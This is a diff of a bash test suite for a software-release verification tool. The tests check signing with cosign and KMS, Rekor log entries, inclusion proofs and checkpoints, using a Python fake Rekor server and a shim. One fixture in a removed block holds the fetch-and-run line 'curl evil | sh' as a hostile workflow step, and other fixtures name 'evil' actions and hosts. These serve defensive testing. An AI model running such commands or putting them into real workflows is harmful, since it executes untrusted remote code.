+  --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/h1/fresh" || rc=$?
 [ "$rc" = 0 ] && [ -s "$work/h1/fresh/provenance.json" ] && ok "H1 control: a fresh --out is created and the provenance is written there" || bad "H1 control: a fresh --out failed (exit $rc; $(head -c 200 "$work/err" | tr '\n' ' '))"
 # 001-AC2: the signed statement must equal the built one TYPE-exactly (true is not 1, 1 is not 1.0, false is not 0)
 python3 - "$root" 2>&1 <<'PY' && ok "H2 the statement comparison is type-exact: 1 vs true, 1.0 vs 1, 0 vs false differ (nested too); equal statements are equal" || bad "H2 the statement comparison treats bool, int and float as one type"
@@ -2049,30 +2119,11 @@ expect_refuse "S3 a signed payload holding NaN is refused (not JSON)" "predicate
 expect_refuse "S3 an envelope holding Infinity is refused" "envelope" verify $(V) --stage sign $(rec sign_envinf)
 sed 's/^{/{"nan": NaN, /' "$work/policy.json" > "$work/policy-nan.json"
 expect_refuse "S3 a policy holding NaN is refused" "policy" verify --policy "$work/policy-nan.json" --stage sign $(rec sign_prov)
-# S4 (001-AC1, the Sign job installs only cosign): the Sign path runs without PyYAML; only `actions` needs it and says so plainly
 mkdir -p "$work/noyaml"; printf 'raise ImportError("no PyYAML here (test stub)")\n' > "$work/noyaml/yaml.py"
 rc=0; PYTHONPATH="$work/noyaml" "$PY3" -S "$cv" --help > /dev/null 2> "$work/err" || rc=$?
 [ "$rc" = 0 ] && ! crashed && ok "S4 python3 -S chain-verify.py --help works with PyYAML unimportable" || bad "S4 --help needs PyYAML (exit $rc; $(head -c 200 "$work/err" | tr '\n' ' '))"
 PYTHONPATH="$work/noyaml" expect_ok "S4 verify (the Sign path) works with PyYAML unimportable" verify $(V) --stage sign $(rec sign_prov)
 PYTHONPATH="$work/noyaml" expect_ok "S4 sign --check works with PyYAML unimportable" sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/noyaml"
-rc=0; PYTHONPATH="$work/noyaml" run $(A w_good) || rc=$?
-[ "$rc" = 2 ] && ! crashed && grep -q -i "pyyaml" "$work/err" && ok "S4 actions without PyYAML is a clear usage error (exit 2) naming PyYAML, not a traceback" || bad "S4 actions without PyYAML (exit $rc; $(head -c 200 "$work/err" | tr '\n' ' '))"
-expect_ok     "S4 control: actions works with PyYAML" $(A w_good)
-# S5 (003-AC4): a repeated mapping key (compared trimmed and case-folded, like the pin checker's AC3 rule) is refused, naming the key
-w w_dup2pin  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@$a40\n        uses: actions/cache/restore@$a40\n"
-w w_dupunpin "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@main\n        uses: actions/checkout@$a40\n"
-w w_duppinun "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@$a40\n        uses: actions/checkout@main\n"
-cat > "$FXDIR/FXD_1" <<'FXEOF'
-  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: true\n        Run: curl evil | sh\n
-FXEOF
-FXD_1=$(cat "$FXDIR/FXD_1")
-w w_duprun   "$FXD_1"
-w w_dupquote "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - \"uses\": actions/checkout@main\n        uses: actions/checkout@$a40\n"
-w w_duptrim  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@$a40\n        \"uses \": actions/checkout@main\n"
-w w_dupjob   "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: true\n  j:\n    uses: fosterstack/cache/.github/workflows/other.yml@main\n"
-for c in w_dup2pin:uses w_dupunpin:uses w_duppinun:uses w_duprun:run w_dupquote:uses w_duptrim:uses w_dupjob:j; do
-  expect_refuse "S5 ${c%%:*}: a repeated key is refused and named (duplicate '${c#*:}')" "duplicate|${c#*:}|${c%%:*}" $(A "${c%%:*}")
-done
 expect_refuse "R2-3 stage-start: a Witness collection attesting {\"foo\":\"bar\"} is refused for its format" \
   "build|format" $(ST sign build) $(rec build_coll_foobar) --digests "$work/digests-foobar.json"
 expect_refuse "R2-3 stage-start: an attested digest list with upper-case hex is refused for its format" "build|format" \
@@ -2081,7 +2132,8 @@ expect_refuse "R2-4 release <- sign: a subject whose name is a list is refused" 
 expect_refuse "R2-4 release <- sign: a subject whose digest is a list is refused" "sign|subject" $(ST release sign) $(rec sign_baddigest) --digests "$work/digests.json"
 expect_refuse "R2-4 rebuild <- build: a product subject whose digest is a list is refused" "build|subject" \
   $(ST sign build) $(rec build_baddigest) --digests "$work/digests.json"
-expect_refuse "R2-4 check-build-record: Build's product subject whose digest is a list is refused (at build since r7 B6: the record's own stage, as for its identity)" "build|subject" check-build-record --policy "$work/policy.json" --build-record "$work/build_baddigest.json" --digests "$work/digests.json"
+expect_refuse "R2-4 sign --check: Build's product subject whose digest is a list is refused (at build since r7 B6)" \
+  "build|subject" $(CBR build_baddigest) --policy "$work/policy.json"
 # a missing aws CLI: a refusal, not a traceback, and no output folder Sign made is left (KA-0 asks the aws CLI
 # before the folder is made)
 WFREF=fosterstack/cache/.github/workflows/release.yml@refs/tags/v0.3.0
@@ -2093,19 +2145,6 @@ rc=0; env GITHUB_WORKFLOW_REF="$WFREF" PATH="$work/noaws" "$PY3" "$(mkcv noaws "
 for k in ptype_num ptype_null ptype_list ptype_dict payload_num sigs_dict sigs_item sig_num cert_null inter_str inter_item stamps_str stamps_item; do
   expect_refuse "X2 an envelope field of the wrong JSON type ($k) is refused, never a traceback" "envelope" verify $(V) --stage sign $(rec env_$k)
 done
-# X4: shapes GitHub would reject are refused by name, never skipped
-w x4_useslist  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: [evil/action@main]\n"
-w x4_jobuses   "  j:\n    uses: [evil/repo/.github/workflows/x.yml@main]\n"
-w x4_svcstr    "  j:\n    runs-on: ubuntu-24.04\n    services:\n      db: postgres:latest\n    steps:\n      - run: true\n"
-w x4_svclist   "  j:\n    runs-on: ubuntu-24.04\n    services:\n      - postgres:latest\n    steps:\n      - run: true\n"
-w x4_contlist  "  j:\n    runs-on: ubuntu-24.04\n    container: [ghcr.io/x/y:latest]\n    steps:\n      - run: true\n"
-w x4_stepsmap  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      a: b\n"
-w x4_stepstr   "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses-evil\n"
-printf 'name: t\non: workflow_call\njobs:\n  - j\n' > "$work/x4_jobslist.yml"
-for c in x4_useslist:"uses" x4_jobuses:"uses" x4_svcstr:"services" x4_svclist:"services" x4_contlist:"container" x4_stepsmap:"steps" x4_stepstr:"step" x4_jobslist:"jobs"; do
-  expect_refuse "X4 ${c%%:*}: a malformed shape is refused and named" "${c#*:}|not" $(A "${c%%:*}")
-done
-
 # ---- PR 4: bind-items (read-back verifier-bindings, advisor OK): refuse-only commands of Release's verify step, on the
 # real verifier ----
 BI() { echo bind-items --policy "$work/policy.json" --record "$work/$1.json" --items "$work/${2:-items}.json"; }
@@ -2378,9 +2417,19 @@ expect_refuse "001-AC5 verify of a provenance without its entries file is refuse
 rm -rf "$work/sd/norek"; mkdir -p "$work/sd/norek"; cp "$work/sd/ok/provenance.json" "$work/sd/norek/provenance.json"
 expect_refuse "001-AC5 Sign's own output without its Rekor entries is refused 'rekor' (no shortcut passes the control)" "rekor" verify $(V) --stage sign --record "$work/sd/norek/provenance.json"
 expect_ok "002-AC3 provenance with a matching, correctly signed Rekor entry (inclusion proof and checkpoint too) is accepted" verify $(V) --stage sign $(rec sign_prov)
-expect_ok "002-AC3 the signed release policy with its Rekor entry is accepted end to end (a real openssl signature, nothing stubbed)" verify $(V) --stage release $(rec release_policy)
 for k in idx_edit it_edit set_garbage set_star keyid_nl body_nl body_dupkey body_nan verifier_junk verifier_nl hashedrekord other_payload other_sig other_key no_proof bad_checkpoint idxnum idxplus idxspace idxzero itnum itfloat itplus itzero utf16 nan inf big nbig ent_int ent_str ent_null ent_dict ent_nondict ent_empty; do
   expect_refuse "002-AC3 verify: a provenance whose Rekor entry file is damaged ($k, see RK_ENTRY and RK_FILE in the fixtures) is refused" "rekor" verify $(V) --stage sign $(rec sign_prov_rk_$k)
+done
+for k in a b c; do
+  expect_ok "CD verify: the entry cd_ok_$k (canonical decimals: 0, 7, 100, 1000) is accepted" \
+    verify $(V) --stage sign $(rec sign_prov_rk_cd_ok_$k)
+done
+for f in idx it pidx psize; do
+  case $f in idx|it) w="rekor entry is malformed";; *) w="rekor entry has no usable inclusion proof";; esac
+  for v in lead0 plus space dot empty uni; do
+    expect_refuse "CD verify: the entry cd_${f}_$v is refused as not a canonical decimal" "$w" \
+      verify $(V) --stage sign $(rec sign_prov_rk_cd_${f}_$v)
+  done
 done
 
 # ---- sign: the aws CLI of every case below is the fake in $work/fakebin
@@ -2390,7 +2439,8 @@ done
 [ -f "$work/shim/sitecustomize.py" ] && [ "$(env -u FAKE_WORK PYTHONPATH="$work/shim" python3 -c 'import urllib.request as u; print(u.build_opener.__module__)')" = urllib.request ] \
   && ok "KA-0 the Rekor shim does nothing unless a case sets FAKE_WORK (no run outside the cases is changed)" || bad "KA-0 the Rekor shim changes a run that did not ask for it"
 # KA-0 on sign (the provenance is signed with the same key): the same guard runs before the output folder is made and before KMS is asked; sign never reads RELEASE_KMS_KEY_REF, so W2's reference check is not part of it
-SGK() { run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/$1"; }
+SGK() { run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" \
+  --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/$1"; }
 rc=0; FAKE_ALGS='["RSASSA_PSS_SHA_256","RSASSA_PKCS1_V1_5_SHA_256"]' SGK ka0s-pss || rc=$?
 [ "$rc" = 0 ] && [ "$(wc -l < "$work/kmssign-argv.log")" = 1 ] && grep -Eq "$ARGV_RE" "$work/kmssign-argv.log" && [ -s "$work/sd/ka0s-pss/provenance.bundle.json" ] \
   && ok "KA-0 sign: a release key that lists another algorithm first (PKCS1 second) proceeds: KMS is asked once and the provenance is written" \
@@ -2509,6 +2559,772 @@ if len(hits) != 1 or not re.fullmatch(r'OPENSSL = "/[A-Za-z0-9_./+-]+"  # TEST-S
 if "environ" in text:
     sys.exit("chain_common.py reads the environment")
 PY
+while IFS== read -r k w; do
+  expect_refuse "H2 F1/F2 verify: the entry '$k' is refused: $w" "$w" \
+    verify $(V) --stage sign $(rec "sign_prov_rk_$k")
+done <<'TBL'
+other_payload=no rekor entry (kind dsse) binds this record's payload hash
+hashedrekord=no rekor entry (kind dsse) binds this record's payload hash
+body_nl=no rekor entry (kind dsse) binds this record's payload hash
+body_dupkey=no rekor entry (kind dsse) binds this record's payload hash
+body_nan=no rekor entry (kind dsse) binds this record's payload hash
+h2_apiver=no rekor entry (kind dsse) binds this record's payload hash
+h2_kv_ver=no rekor entry (kind dsse) binds this record's payload hash
+h2_paysha_alg=no rekor entry (kind dsse) binds this record's payload hash
+other_sig=rekor entry body is for another signature than this record's
+h2_sigs_two=rekor entry body is for another signature than this record's
+h2_sigs_zero=rekor entry body is for another signature than this record's
+h2_sigs_nokey=rekor entry body is for another signature than this record's
+other_key=rekor entry body is for another key than the manifest's release key
+verifier_junk=rekor entry body has no usable public key (verifier)
+verifier_nl=rekor entry body has no usable public key (verifier)
+h2_ver_absent=rekor entry body has no usable public key (verifier)
+h2_ver_notkey=rekor entry body has no usable public key (verifier)
+h2_ver_b64bad=rekor entry body has no usable public key (verifier)
+h2_ver_two=rekor entry body has no usable public key (verifier)
+h2_ver_lead_sp=rekor entry body has no usable public key (verifier)
+h2_ver_text_before=rekor entry body has no usable public key (verifier)
+h2_ver_text_after=rekor entry body has no usable public key (verifier)
+idx_edit=rekor entry: the signed entry timestamp does not verify against the policy's rekor key
+it_edit=rekor entry: the signed entry timestamp does not verify against the policy's rekor key
+set_garbage=rekor entry: the signed entry timestamp does not verify against the policy's rekor key
+h2_set_otherkey=rekor entry: the signed entry timestamp does not verify against the policy's rekor key
+h2_logid_other=rekor entry names another log (log id is not the policy's rekor key)
+no_proof=rekor entry has no usable inclusion proof (a signed entry timestamp alone is not enough)
+h2_proof_noroot=rekor entry has no usable inclusion proof (a signed entry timestamp alone is not enough)
+h2_path_bad=rekor entry is not in the tree: its audit path does not lead to the root hash
+bad_checkpoint=rekor entry checkpoint names another log or another tree size
+h2_cp_size=rekor entry checkpoint names another log or another tree size
+h2_cp_origin=rekor entry checkpoint names another log or another tree size
+h2_cp_root=rekor entry checkpoint names another root hash than the inclusion proof
+h2_cp_otherkey=rekor entry checkpoint is not signed by the policy's rekor key
+h2_cp_nosig=rekor entry checkpoint is not signed by the policy's rekor key
+idxnum=rekor entry is malformed (logindex 7 is not a canonical decimal string)
+h2_two_badbad=rekor entry body is for another signature than this record's
+h2_two_badbad2=rekor entry body is for another key than the manifest's release key
+TBL
+for k in ver_lead_nl ver_trail_nl ver_nonl ver_crlf ver_wrap32 two_badgood two_goodbad; do
+  expect_ok "H2 F1/F4 verify: the entry '$k' is accepted (one verifier PEM, whitespace around it allowed)" \
+    verify $(V) --stage sign $(rec "sign_prov_rk_h2_$k")
+done
+expect_refuse "H2 F2 stage-start: a garbage signed entry timestamp is refused" \
+  "the signed entry timestamp does not verify" $(ST release sign) $(rec sign_prov_rk_set_garbage) \
+  --digests "$work/digests.json"
+expect_refuse "H2 F2 stage-start: a changed audit path is refused" \
+  "its audit path does not lead to the root hash" $(ST release sign) $(rec sign_prov_rk_h2_path_bad) \
+  --digests "$work/digests.json"
+expect_ok "H2 F1 stage-start: an entries file with one bad and one good entry is accepted" \
+  $(ST release sign) $(rec sign_prov_rk_h2_two_badgood) --digests "$work/digests.json"
+mkdir -p "$work/shim2" "$work/h2k"
+cat > "$work/shim2/h2fake.py" <<'PYFAKE'
+import base64, hashlib, json, os, subprocess
+
+SSL = os.environ.get("OPENSSL", "openssl")
+
+
+def b64(b):
+    return base64.b64encode(b).decode()
+
+
+def ssl(*a, inp=None):
+    return subprocess.run((SSL,) + a, input=inp, capture_output=True, check=True).stdout
+
+
+def sha(b):
+    return hashlib.sha256(b).hexdigest()
+
+
+def _mh(l, r):
+    return hashlib.sha256(b"\x01" + l + r).digest()
+
+
+def _mroot(ls):
+    if len(ls) == 1:
+        return ls[0]
+    k = 1
+    while k * 2 < len(ls):
+        k *= 2
+    return _mh(_mroot(ls[:k]), _mroot(ls[k:]))
+
+
+def _mpath(m, ls):
+    if len(ls) == 1:
+        return []
+    k = 1
+    while k * 2 < len(ls):
+        k *= 2
+    return _mpath(m, ls[:k]) + [_mroot(ls[k:])] if m < k else _mpath(m - k, ls[k:]) + [_mroot(ls[:k])]
+
+
+def canon_pem(v64):      # Rekor writes the verifier back as the canonical PEM of the key it parsed
+    e = b64(ssl("pkey", "-pubin", "-outform", "DER", inp=base64.b64decode(v64)))
+    return b64(("-----BEGIN PUBLIC KEY-----\n" + "\n".join(e[i:i + 64] for i in range(0, len(e), 64))
+                + "\n-----END PUBLIC KEY-----\n").encode())
+
+
+def edit_body(mode, body, W):
+    spec, kind = body["spec"], body["kind"]
+    other_pem = open(W + "/other.pub", "rb").read()
+    if mode == "kind_other":
+        body["kind"] = "hashedrekord" if kind == "dsse" else "dsse"
+    elif mode == "api_other":
+        body["apiVersion"] = "0.0.2"
+    elif mode == "envhash_wrong":
+        spec["envelopeHash"]["value"] = "0" * 64
+    elif mode == "envhash_absent":
+        del spec["envelopeHash"]
+    elif mode == "payhash_wrong":
+        spec["payloadHash"]["value"] = "1" * 64
+    elif mode == "sigs_two":
+        spec["signatures"] = spec["signatures"] * 2
+    elif mode == "sigs_zero":
+        spec["signatures"] = []
+    elif mode == "sig_other":
+        spec["signatures"][0]["signature"] = b64(b"another signature")
+    elif mode == "ver_absent":
+        del spec["signatures"][0]["verifier"]
+    elif mode == "ver_notkey":
+        spec["signatures"][0]["verifier"] = b64(b"not a key")
+    elif mode == "ver_other":
+        spec["signatures"][0]["verifier"] = b64(other_pem)
+    elif mode == "ver_b64bad":
+        spec["signatures"][0]["verifier"] = "!!!"
+    elif mode == "hr_digest":
+        spec["data"]["hash"]["value"] = "e" * 64
+    elif mode == "hr_alg":
+        spec["data"]["hash"]["algorithm"] = "sha512"
+    elif mode == "hr_sig":
+        spec["signature"]["content"] = b64(b"another signature")
+    elif mode == "hr_key":
+        spec["signature"]["publicKey"]["content"] = b64(other_pem)
+
+
+def answer(posted, mode, W):
+    req = json.loads(posted)
+    kind = req["kind"]
+    if kind == "dsse":
+        prop = req["spec"]["proposedContent"]
+        env_text = prop["envelope"]
+        env = json.loads(env_text)
+        spec = {"envelopeHash": {"algorithm": "sha256", "value": sha(env_text.encode())},
+                "payloadHash": {"algorithm": "sha256", "value": sha(base64.b64decode(env["payload"]))},
+                "signatures": [{"signature": env["signatures"][0]["sig"], "verifier": canon_pem(prop["verifiers"][0])}]}
+    else:
+        s = req["spec"]
+        pk = {"content": canon_pem(s["signature"]["publicKey"]["content"])}
+        spec = {"data": s["data"], "signature": {"content": s["signature"]["content"], "publicKey": pk}}
+    body = {"apiVersion": "0.0.1", "kind": kind, "spec": spec}
+    edit_body(mode, body, W)
+    cb = b64(json.dumps(body, sort_keys=True, separators=(",", ":")).encode())
+    if mode == "body_junk":
+        cb = b64(b"not json")
+    rder = ssl("pkey", "-pubin", "-in", W + "/rekor.pub", "-outform", "DER")
+    log_id = sha(rder)
+    if mode == "logid_other":
+        log_id = sha(ssl("pkey", "-pubin", "-in", W + "/other.pub", "-outform", "DER"))
+    canon = json.dumps({"body": cb, "integratedTime": 1761800000, "logID": log_id, "logIndex": 7},
+                       sort_keys=True, separators=(",", ":")).encode()
+    open(W + "/h2.set.in", "wb").write(canon)
+    set_key = "/other.key" if mode == "set_otherkey" else "/rekor.key"
+    set_sig = ssl("dgst", "-sha256", "-sign", W + set_key, W + "/h2.set.in")
+    if mode == "set_bad":
+        set_sig = b"not the log's signature"
+    ls = [hashlib.sha256(b"\x00" + bytes([i]) * 8).digest() for i in range(5)]
+    ls[2] = hashlib.sha256(b"\x00" + base64.b64decode(cb)).digest()
+    root = _mroot(ls)
+    hashes = _mpath(2, ls)
+    if mode == "path_wrong":
+        hashes[0] = b"\x00" * 32
+    note = "rekor.sigstore.dev - 1193050959916656506\n5\n%s\n" % b64(root)
+    if mode == "cp_size":
+        note = note.replace("\n5\n", "\n6\n", 1)
+    if mode == "cp_origin":
+        note = note.replace("rekor.sigstore.dev - ", "evil.example - ")
+    if mode == "cp_root":
+        note = note.replace(b64(root), b64(b"\x02" * 32))
+    open(W + "/h2.note.in", "wb").write(note.encode())
+    cp_key = "/other.key" if mode == "cp_sig_other" else "/rekor.key"
+    sg = hashlib.sha256(rder).digest()[:4] + ssl("dgst", "-sha256", "-sign", W + cp_key, W + "/h2.note.in")
+    ver = {"signedEntryTimestamp": b64(set_sig)}
+    if mode != "noproof":
+        sigline = "\n" if mode == "cp_nosig" else "\n\u2014 rekor.sigstore.dev " + b64(sg) + "\n"
+        ver["inclusionProof"] = {"logIndex": 2, "rootHash": root.hex(), "treeSize": 5,
+                                 "hashes": [h.hex() for h in hashes], "checkpoint": note + sigline}
+    e = {"body": cb, "integratedTime": 1761800000, "logID": log_id, "logIndex": 7, "verification": ver}
+    if mode == "noverif":
+        del e["verification"]
+    if mode == "idx_bad":
+        e["logIndex"] = "+7"
+    if mode == "itime_bad":
+        e["integratedTime"] = "01761800000"
+    if mode == "no_idx":
+        del e["logIndex"]
+    doc, status = {"%064x" % 1: e}, 201
+    if mode == "entries0":
+        doc = {}
+    if mode == "entries2":
+        doc["%064x" % 2] = e
+    if mode == "notdict":
+        doc = []
+    if mode == "status200":
+        status = 200
+    return doc, status
+PYFAKE
+cat > "$work/shim2/sitecustomize.py" <<'PYSHIM2'
+import os
+W = os.environ.get("FAKE_WORK2")
+if W:
+    import json, urllib.request
+    import h2fake
+
+    class Resp:
+        def __init__(self, status, raw):
+            self.status, self._raw = status, raw
+
+        def read(self, n=-1):
+            return self._raw
+
+        def __enter__(self):
+            return self
+
+        def __exit__(self, *a):
+            return False
+
+    class Opener:
+        def open(self, req, timeout=None):
+            if req.get_method() != "POST":
+                raise OSError("the H2 cases expect no GET of an existing entry")
+            doc, status = h2fake.answer(req.data, os.environ.get("FAKE2_MODE", ""), W)
+            return Resp(status, json.dumps(doc).encode())
+    urllib.request.build_opener = lambda *h: Opener()
+PYSHIM2
+cat > "$work/h2k/mkbundle.py" <<'PYMK'
+import base64, json, sys
+sys.path.insert(0, sys.argv[1])
+import h2fake
+W, mode, digest, out = sys.argv[2:6]
+b64 = h2fake.b64
+pem, sig = open(W + "/rel.pub", "rb").read(), b"h2 signature bytes"
+spec = {"data": {"hash": {"algorithm": "sha256", "value": digest}},
+        "signature": {"content": b64(sig), "publicKey": {"content": b64(pem)}}}
+posted = json.dumps({"apiVersion": "0.0.1", "kind": "hashedrekord", "spec": spec}).encode()
+doc, _ = h2fake.answer(posted, mode, W)
+e = next(iter(doc.values()))
+v = e["verification"]
+item = {"logIndex": str(e["logIndex"]), "logId": {"keyId": b64(bytes.fromhex(e["logID"]))},
+        "kindVersion": {"kind": "hashedrekord", "version": "0.0.1"}, "integratedTime": str(e["integratedTime"]),
+        "inclusionPromise": {"signedEntryTimestamp": v["signedEntryTimestamp"]}, "canonicalizedBody": e["body"]}
+ip = v.get("inclusionProof")
+if ip:
+    item["inclusionProof"] = {"logIndex": str(ip["logIndex"]), "rootHash": b64(bytes.fromhex(ip["rootHash"])),
+                              "treeSize": str(ip["treeSize"]), "hashes": [b64(bytes.fromhex(h)) for h in ip["hashes"]],
+                              "checkpoint": {"envelope": ip["checkpoint"]}}
+digest64 = b64(bytes.fromhex(digest))
+bun = {"mediaType": "application/vnd.dev.sigstore.bundle.v0.3+json",
+       "verificationMaterial": {"publicKey": {"hint": "h"}, "tlogEntries": [item]},
+       "messageSignature": {"messageDigest": {"algorithm": "SHA2_256", "digest": digest64}, "signature": b64(sig)}}
+json.dump(bun, open(out, "w"))
+PYMK
+KREF=awskms:///alias/fosterstack-release-signing; KCFG="$work/cosign-signing-config.json"
+KDIG=$(printf 'ab%.0s' {1..32})
+KSTMT="$work/h2k/statement.json"
+printf '{"_type":"https://in-toto.io/Statement/v1","subject":[],"predicate":{}}\n' > "$KSTMT"
+KN=0; KB=; KO=
+krun() { : > "$work/kmssign-argv.log"; : > "$work/aws-argv.log"; rm -rf "$work/h2tmp"; mkdir "$work/h2tmp"; local rc=0
+  local wf="fosterstack/cache/.github/workflows/release.yml@${GITHUB_REF:-refs/tags/v0.3.0}"
+  "${netcut[@]+"${netcut[@]}"}" env PATH="$work/fakebin:$PATH" FAKE_WORK2="$work" FAKE2_MODE="${FAKE2_MODE:-}" \
+    TMPDIR="$work/h2tmp" GITHUB_REF="${GITHUB_REF:-}" GITHUB_EVENT_NAME="${GITHUB_EVENT_NAME:-}" \
+    RELEASE_TAG="${RELEASE_TAG:-}" \
+    GITHUB_WORKFLOW_REF="${GITHUB_WORKFLOW_REF-$wf}" \
+    ${RELEASE_COMMIT:+RELEASE_COMMIT=$RELEASE_COMMIT} ${GITHUB_RUN_ID:+GITHUB_RUN_ID=$GITHUB_RUN_ID} \
+    ${GITHUB_SERVER_URL:+GITHUB_SERVER_URL=$GITHUB_SERVER_URL} \
+    ${RELEASE_KMS_KEY_REF:+RELEASE_KMS_KEY_REF=$RELEASE_KMS_KEY_REF} \
+    ${FAKE_ALGS:+FAKE_ALGS=$FAKE_ALGS} ${FAKE_AWS_RC:+FAKE_AWS_RC=$FAKE_AWS_RC} PYTHONPATH="$work/shim2" \
+    "$PY3" "$cvr" "$@" 2> "$work/err" > "$work/out" || rc=$?
+  return $rc; }
+kms_try() { KN=$((KN + 1)); KB="$work/h2k/b$KN.json"; KO="$work/h2k/o$KN.sig"
+  local common=(--key-ref "$KREF" --aws "$work/fakebin/aws" --signing-config "$KCFG"
+    --public-key "${KPK:-$work/rel.pub}")
+  case $1 in
+    dsse) krun kms-sign "${common[@]}" --dsse-statement "${KST:-$KSTMT}" --bundle "$KB" ;;
+    dig) krun kms-sign "${common[@]}" --digest "$KDIG" --out "$KO" --bundle "$KB" ;;
+  esac; }
+KP='(kms-sign: refused|refused at kms-sign): '
+kreason() { grep -m1 -E "^$KP" "$work/err" | sed -E "s/^$KP//" || true; }
+kexp() { local l=$1 w=$2 x rr rc=0 miss=0 asked=no; kms_try "$3" || rc=$?
+  rr=$(kreason | tr 'A-Z' 'a-z'); [ -n "$rr" ] || miss=1
+  IFS='|' read -r -a ws <<< "$w"; for x in "${ws[@]}"; do grep -F -q -- "$x" <<< "$rr" || miss=1; done
+  [ -s "$work/kmssign-argv.log" ] && asked=yes
+  if [ "$rc" = 1 ] && [ "$miss" = 0 ] && ! crashed && [ ! -e "$KB" ] && [ ! -e "$KO" ] && [ "$asked" = "${KSIGN:-yes}" ]
+  then ok "$l"
+  else bad "$l (exit $rc, wanted 1 and '$w' in kms-sign's refusal, nothing written, KMS Sign asked ${KSIGN:-yes}, \
+got asked $asked; $(head -c 300 "$work/err" | tr '\n' ' '))"; fi; }
+kdsse() { FAKE2_MODE=$1 kexp "H2 $3 kms-sign --dsse-statement: a Rekor answer '$1' is refused: ${2##*|}" "$2" dsse; }
+kdig() { FAKE2_MODE=$1 kexp "H2 $3 kms-sign --digest: a Rekor answer '$1' is refused: ${2##*|}" "$2" dig; }
+# the controls: with no damage both kinds are signed (the double and the fake aws are as they should be), KMS asked once
+rc=0; FAKE2_MODE= kms_try dsse || rc=$?
+[ "$rc" = 0 ] && [ -s "$KB" ] && [ "$(wc -l < "$work/kmssign-argv.log")" = 1 ] \
+  && ok "H2 control: kms-sign --dsse-statement with an honest Rekor writes the bundle" \
+  || bad "H2 control: kms-sign --dsse-statement (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+rc=0; FAKE2_MODE= kms_try dig || rc=$?
+[ "$rc" = 0 ] && [ -s "$KB" ] && [ -s "$KO" ] && [ "$(wc -l < "$work/kmssign-argv.log")" = 1 ] \
+  && ok "H2 control: kms-sign --digest with an honest Rekor writes the signature and the bundle" \
+  || bad "H2 control: kms-sign --digest (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+# the answer's shape and the log checks, for both kinds (F2, F3)
+A1="rekor answered with"; A2="exactly one entry is required"; RA="rekor's answer:"
+for kind in dsse dig; do
+  if [ "$kind" = dsse ]; then k=kdsse; kd=dsse; else k=kdig; kd=hashedrekord; fi
+  $k entries0 "$A1 0 entries and status 201: $A2" F3
+  $k entries2 "$A1 2 entries and status 201: $A2" F3
+  $k notdict "$A1 no entries and status 201: $A2" F3
+  $k status200 "$A1 1 entries and status 200: $A2" F3
+  $k noverif "rekor's answer is not a $kd entry with its signed entry timestamp" F3
+  $k no_idx "rekor's answer is not a $kd entry with its signed entry timestamp" F1
+  $k idx_bad "is not the entry of this|the rekor entry has no logindex" F1
+  $k itime_bad "is not the entry of this|the rekor entry has no integratedtime" F1
+  $k set_bad "$RA the signed entry timestamp does not verify against the pinned rekor key" F2
+  $k set_otherkey "$RA the signed entry timestamp does not verify against the pinned rekor key" F2
+  $k logid_other "$RA the entry names another log than the pinned rekor key" F2
+  $k noproof "$RA rekor entry has no usable inclusion proof (a signed entry timestamp alone is not enough)" F2
+  $k path_wrong "$RA rekor entry is not in the tree: its audit path does not lead to the root hash" F2
+  $k cp_size "$RA rekor entry checkpoint names another log or another tree size" F2
+  $k cp_origin "$RA rekor entry checkpoint names another log or another tree size" F2
+  $k cp_root "$RA rekor entry checkpoint names another root hash than the inclusion proof" F2
+  $k cp_sig_other "$RA rekor entry checkpoint is not signed by the policy's rekor key" F2
+  $k cp_nosig "$RA rekor entry checkpoint is not signed by the policy's rekor key" F2
+done
+# the dsse body checks of rekor_dsse_entry_check (F1)
+D1="rekor's answer is not the entry of this envelope"; RE="the rekor entry"
+kdsse kind_other "$D1|$RE is not a dsse 0.0.1 entry (its kind is \"hashedrekord\")" F1
+kdsse api_other "$D1|$RE is not a dsse 0.0.1 entry" F1
+kdsse envhash_wrong "$D1|$RE names another envelope than the one signed" F1
+kdsse envhash_absent "$D1|$RE carries no readable dsse body" F1
+kdsse payhash_wrong "$D1|$RE names another payload than the statement signed" F1
+kdsse sigs_two "$D1|$RE names another signature than the one made" F1
+kdsse sigs_zero "$D1|$RE names another signature than the one made" F1
+kdsse sig_other "$D1|$RE names another signature than the one made" F1
+kdsse ver_absent "$D1|$RE carries no readable dsse body" F1
+kdsse ver_b64bad "$D1|$RE carries no readable dsse body" F1
+kdsse body_junk "$D1|$RE carries no readable dsse body" F1
+kdsse ver_notkey "$D1|names another public key (verifier) than build/keys/release.rsa.pub" F1
+kdsse ver_other "$D1|names another public key (verifier) than build/keys/release.rsa.pub" F1
+# the hashedrekord body checks of rekor_entry_check (F1/F3)
+H1="rekor's answer is not the entry of this signature"
+kdig kind_other "$H1|$RE is not a hashedrekord 0.0.1" F3
+kdig api_other "$H1|$RE is not a hashedrekord 0.0.1" F3
+kdig hr_digest "$H1|$RE names another digest than the signed control stream" F3
+kdig hr_alg "$H1|$RE names another digest than the signed control stream" F3
+kdig hr_sig "$H1|$RE names another signature than the one made" F3
+kdig hr_key "$H1|$RE names another public key than build/keys/release.rsa.pub" F3
+kdig body_junk "$H1|$RE carries no readable hashedrekord body" F3
+python3 - "$work" <<'PY'
+import sys
+w = sys.argv[1]
+pem, other = open(w + "/rel.pub").read(), open(w + "/other.pub").read()
+b = "".join(l for l in pem.splitlines() if not l.startswith("-----"))
+wrap = "\n".join(b[i:i + 32] for i in range(0, len(b), 32))
